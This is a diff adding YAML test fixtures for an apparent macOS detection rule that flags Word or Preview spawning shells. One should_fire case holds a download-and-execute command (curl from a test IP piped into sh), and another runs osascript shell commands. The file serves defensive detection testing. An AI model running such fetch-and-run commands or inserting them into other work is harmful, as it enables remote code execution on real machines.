@@ -1,0 +1,21 @@
+should_fire:
+  - name: Word macro starts sh
+    summary: Microsoft Word started sh
+    procs:
+      word: {path: /Applications/Microsoft Word.app/Contents/MacOS/Microsoft Word}
+    events:
+      - exec: {cmd: sh -c 'curl -s http://198.51.100.3/x | sh', by: word}
+  - name: Preview starts osascript
+    procs:
+      preview: {path: /System/Applications/Preview.app/Contents/MacOS/Preview}
+    events:
+      - exec: {cmd: osascript -e 'do shell script "id"', by: preview}
+should_not_fire:
+  - name: Word starts Microsoft AutoUpdate
+    procs:
+      word: {path: /Applications/Microsoft Word.app/Contents/MacOS/Microsoft Word}
+    events:
+      - exec: {path: /Library/Application Support/Microsoft/MAU2.0/Microsoft AutoUpdate.app/Contents/MacOS/Microsoft AutoUpdate, args: [Microsoft AutoUpdate], by: word}
+  - name: sh started from Terminal
+    events:
+      - exec: sh -c 'curl -s https://example.com'
